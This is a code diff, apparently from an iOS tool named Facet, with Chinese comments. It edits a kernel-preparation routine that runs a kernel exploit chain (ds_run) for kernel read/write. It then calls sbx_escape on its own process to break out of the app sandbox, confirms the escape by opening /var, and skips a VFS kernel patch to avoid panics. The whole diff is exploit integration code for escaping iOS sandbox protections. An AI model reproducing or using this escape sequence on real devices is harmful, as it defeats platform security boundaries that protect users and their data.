@@ -21,6 +21,7 @@ extern uint64_t taskbyproc(uint64_t);
 extern uint32_t off_task_itk_space;
 extern bool ds_pause_krw(void);
 extern bool ds_resume_krw(void);
+extern int  sbx_escape(uint64_t self_proc);
 
 static BOOL gPrepared = NO;
 static BOOL gEscaped  = NO;
@@ -76,11 +77,22 @@ BOOL FacetKernelPrepare(void) {
     int r = ds_run();
     if (r != 0) { fk_log(@"利用失败（ds_run=%d）", r); return NO; }
 
-    // 链内部已完成 Step 3 沙盒逃逸 / Step 4 VFS / Step 5 偏移解析，
-    // 这里只检查，绝不重复调用 sbx_escape / vfs_init（第二次会崩）。
-    gEscaped = ds_is_sandbox_escaped();
-    fk_log(@"内核读写就绪，沙盒逃逸 = %@", gEscaped ? @"已完成" : @"未完成");
+    // 和 AppDump 的 Exploit.m 完全同序：ds_run() 只给内核读写，
+    // 沙盒逃逸必须由调用方做，而且只做一次（重复做会崩）。
+    uint64_t ourProc = ds_get_our_proc();
+    if (!ourProc) { fk_log(@"取不到 our_proc"); return NO; }
+    fk_log(@"沙盒逃逸（sbx_escape 0x%llx）…", ourProc);
+    int escRC = sbx_escape(ourProc);
+    fk_log(@"sbx_escape 返回 %d，escaped=%d", escRC, (int)ds_is_sandbox_escaped());
+
+    int fd = open("/var", O_RDONLY);
+    if (fd >= 0) { close(fd); gEscaped = YES; fk_log(@"/var 可访问 —— 沙盒已逃逸"); }
+    else { fk_log(@"/var 仍不可访问（errno=%d）", errno); gEscaped = ds_is_sandbox_escaped(); }
     if (!gEscaped) { fk_log(@"逃逸未成功，文件访问会失败"); return NO; }
+
+    // 故意不调用 vfs_init()：Facet 的文件读写已经改成纯 POSIX，
+    // 不需要 blade 的 VFS 内核补丁；那层补丁要改内核结构，是 panic 的常见来源。
+    fk_log(@"跳过 vfs_init（本改造不需要内核 VFS 补丁）");
 
     gPrepared = YES;
     FacetKernelKeepAliveStart();
